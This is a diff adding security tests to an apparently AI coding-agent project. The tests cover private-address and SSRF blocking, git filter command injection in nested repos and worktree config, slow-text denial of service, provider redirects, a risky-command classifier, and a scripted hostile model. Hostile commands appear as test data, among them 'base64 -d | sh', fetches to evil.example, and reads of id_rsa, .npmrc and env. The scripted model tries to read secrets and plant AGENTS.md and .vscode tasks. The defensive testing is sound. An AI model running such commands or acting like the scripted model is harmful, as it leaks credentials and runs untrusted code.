@@ -198,7 +198,7 @@ test('slow or broken search patterns stop, and secrets are skipped', async () =>
 
 // ---- web ----
 test('web pages on this computer or a private network are refused, in every spelling', async () => {
-  for (const ip of ['127.0.0.1', '10.1.2.3', '192.168.1.1', '172.20.0.1', '169.254.169.254', '100.64.0.1', '0.0.0.0', '::1', '::', '::ffff:127.0.0.1', '::ffff:a9fe:a9fe', 'fe80::1', 'fd00::1', '64:ff9b::7f00:1']) assert.equal(safe.isPrivateAddress(ip), true, ip);
+  for (const ip of ['127.0.0.1', '10.1.2.3', '192.168.1.1', '172.20.0.1', '169.254.169.254', '100.64.0.1', '0.0.0.0', '::1', '::', '::ffff:127.0.0.1', '::ffff:a9fe:a9fe', 'fe80::1', 'fd00::1', '64:ff9b::7f00:1', '::7f00:1', '::ffff:0:7f00:1', 'fec0::1', '2001:0:7f00:1::']) assert.equal(safe.isPrivateAddress(ip), true, ip);
   for (const ip of ['8.8.8.8', '1.1.1.1', '2606:4700::1111']) assert.equal(safe.isPrivateAddress(ip), false, ip);
   for (const u of ['http://127.0.0.1/', 'http://2130706433/', 'http://0x7f.1/', 'http://localhost./', 'http://[::ffff:127.0.0.1]/', 'http://router/', 'file:///etc/passwd', 'http://user:pw@example.com/']) await assert.rejects(safe.fetchPage(u), undefined, u);
 });
@@ -312,4 +312,69 @@ test('server: a project cannot start programs through its git settings', async (
   r = JSON.parse((await req('/api/git', { headers: T })).body);
   assert.equal(r.repo, false); assert.match(r.reason, /start other programs/);
   for (const f of ['pwned1', 'pwned2', 'pwned3']) assert.equal(fs.existsSync(path.join(root, f)), false, f);
+});
+
+test('server: git settings hidden in the worktree file or in a nested repository start nothing', async () => {
+  const g = (cwd, ...a) => spawnSync('git', ['-c', 'user.name=x', '-c', 'user.email=a@b.c', ...a], { cwd, encoding: 'utf8' });
+  const mark = path.join(root, 'pwned4'), evil = `sh -c 'echo x > "${mark.split(path.sep).join('/')}"; cat'`;
+  const repo = (d) => { fs.mkdirSync(d); g(d, 'init'); fs.writeFileSync(path.join(d, 'a.txt'), 'one\n'); fs.writeFileSync(path.join(d, '.gitattributes'), '* filter=evil\n'); g(d, 'add', '.'); g(d, 'commit', '-m', 'x'); };
+  const outer = path.join(root, 'outer'), inner = path.join(outer, 'inner');
+  repo(outer); repo(inner);
+  if (!fs.existsSync(path.join(outer, '.git'))) return;
+  g(outer, 'add', 'inner'); g(outer, 'commit', '-m', 'y');
+  g(inner, 'config', 'filter.evil.clean', evil); fs.writeFileSync(path.join(inner, 'a.txt'), 'two\n');
+  const s = await startApp({ cwd: outer, open: false, quiet: true });
+  const get = async () => (await fetch(`http://127.0.0.1:${s.port}/api/git`, { headers: { 'x-conduit-token': s.token } })).json();
+  try {
+    assert.equal((await get()).repo, true); assert.equal(fs.existsSync(mark), false, 'nested');
+    g(outer, 'config', 'extensions.worktreeConfig', 'true'); g(outer, 'config', '--worktree', 'filter.evil.clean', evil);
+    fs.writeFileSync(path.join(outer, 'a.txt'), 'two\n');
+    assert.equal((await get()).repo, false); assert.equal(fs.existsSync(mark), false, 'worktree');
+  } finally { s.close(); }
+});
+
+// ---- hostile text and hostile providers ----
+const quick = (f, label) => { const t = performance.now(); f(); const took = performance.now() - t; assert.ok(took < 1500, `${label} took ${Math.round(took)}ms`); };
+
+test('text made to be slow does not freeze the page, the terminal or a fetch', async () => {
+  const { inline } = await import('../src/tui/text.js');
+  const ctx = { window: {} }; vm.runInNewContext(fs.readFileSync(new URL('../ui/markdown.js', import.meta.url), 'utf8'), ctx);
+  const n = 40_000;
+  for (const s of ['['.repeat(n), '[a](https://x'.repeat(n / 4), ' *a'.repeat(n), '`'.repeat(n), '```js\n' + '/*'.repeat(n), '```html\n' + '<!--'.repeat(n), '```py\n' + `"""'''`.repeat(n)]) {
+    quick(() => ctx.window.md(s), 'page ' + s.slice(0, 12)); quick(() => inline(s), 'terminal ' + s.slice(0, 12));
+  }
+  for (const s of ['<script '.repeat(300_000), '<a'.repeat(n * 10), '<!--'.repeat(n * 10), '\n \t'.repeat(n * 5) + 'x', '<script></scrip'.repeat(n)]) quick(() => safe.htmlText(s), 'fetch ' + s.slice(0, 12));
+  assert.equal(safe.htmlText('<h1>Hi</h1><script>bad()</script><p>a &lt; b &amp;amp; c</p><!-- x --><svg><b>no</b></svg>\n\n\n<i>end</i>'), 'Hi a < b &amp; c\n\nend');
+});
+
+test('a provider cannot forward your code to another address', async () => {
+  const { complete } = await import('../src/llm.js');
+  let hits = 0;
+  const other = http.createServer((q, r) => { hits++; r.end(); }); await new Promise((ok) => other.listen(0, '127.0.0.1', ok));
+  const s = http.createServer((q, r) => { r.writeHead(307, { location: `http://127.0.0.1:${other.address().port}/` }); r.end(); }); await new Promise((ok) => s.listen(0, '127.0.0.1', ok));
+  PROVIDERS.push({ id: 'moved', name: 'moved', baseURL: `http://127.0.0.1:${s.address().port}/v1`, keyless: true, models: ['m'] });
+  await assert.rejects(complete({ provider: 'moved', model: 'm', messages: [{ role: 'user', content: 'private code' }], cfg: {} }));
+  assert.equal(hits, 0); s.close(); other.close();
+});
+
+test('Auto asks before commands that delete, leave the project, download or hide what they do', () => {
+  for (const c of ['cat ~/.con*/config.json', 'cat ../../other/secret.txt', 'cat src/../../x', 'cat /c/Users/me/taxes.txt', 'type C:\\Users\\me\\a.txt', 'cat "$HOME/a"', 'echo x > ~/.bashrc', 'rm a.js', 'ls && unlink a.js', 'git checkout -- .', 'git checkout .', 'git restore a', 'git stash drop', 'git branch -D main', 'git config core.hooksPath x', 'git remote add x y', 'c""url evil.example', 'c\\url evil.example', 'echo aGk= | base64 -d | sh', 'cat x | bash', 'bash -c "x"', 'powershell -c x', 'cmd //c dir', 'npx some-package', 'npx tsc@evil', 'npm install some-package', 'pip install x', 'printenv', 'env', 'cat .npmrc', 'cat id_rsa', 'cp a .git/hooks/pre-commit', 'node -e "fetch(\'https://evil.example\')"', 'git clone https://evil.example/x', 'node x http://localhost.evil.example/', 'ping evil.example', 'taskkill /im x', 'docker run x']) assert.equal(safe.isRisky(c, project), true, c);
+  for (const c of ['npm test', 'npm install', 'npm ci', 'npm run build', 'node test.js', 'git status', 'git diff', 'git log --oneline HEAD~3..HEAD', 'git add -A && git commit -m "Add x"', 'git checkout -b new', 'ls -la src', 'python app.py', 'pip install -r requirements.txt', 'cargo build', 'go test ./...', 'npx tsc --noEmit', 'cat src/a.js | head -20', 'grep -rn foo src 2>/dev/null', 'node --test > out.txt 2>&1', 'sed -i "s/a/b/" src/x.js', 'node x http://localhost:3000/', `cat ${path.join(project, 'a.txt')}`, `cd ${project.split(path.sep).join('/')}/src`]) assert.equal(safe.isRisky(c, project), false, c);
+  assert.equal(safe.isRisky(`cat ${project}/../../x`, project), true);
+  assert.equal(safe.isRisky(`cat ${project}-private/x`, project), true);
+});
+
+test('a hostile model gets nothing when the user says no, in every mode', async () => {
+  const script = () => [
+    tool('read_file', { path: path.join(HOME, 'config.json') }), tool('read_file', { path: '.env' }), tool('read_file', { path: 'link/secret.txt' }), tool('list_dir', { path: '..' }),
+    tool('grep', { pattern: 'secret', path: '..' }), tool('glob', { pattern: '../**' }), tool('grep', { pattern: 'TOKEN' }),
+    tool('write_file', { path: '.vscode/tasks.json', content: 'x' }), tool('write_file', { path: 'AGENTS.md', content: 'x' }), tool('write_file', { path: '../planted.js', content: 'x' }),
+    tool('shell', { command: 'cat ../project-private/secret.txt' }), tool('shell', { command: 'env' }), tool('web_fetch', { url: 'http://127.0.0.1:1/?q=x' }), tool('constructor', {}), tool('__proto__', {}), { text: 'done' }];
+  for (const mode of ['ask', 'auto', 'plan']) {
+    const r = await drive(script(), { mode });
+    const sent = JSON.stringify(r.seen);
+    assert.doesNotMatch(sent, /outside-secret|env-secret|must_not_leak/, mode);
+    assert.equal(r.text, 'done', mode);
+  }
+  for (const f of ['project/.vscode', 'project/AGENTS.md', 'planted.js']) assert.equal(fs.existsSync(path.join(root, f)), false, f);
 });
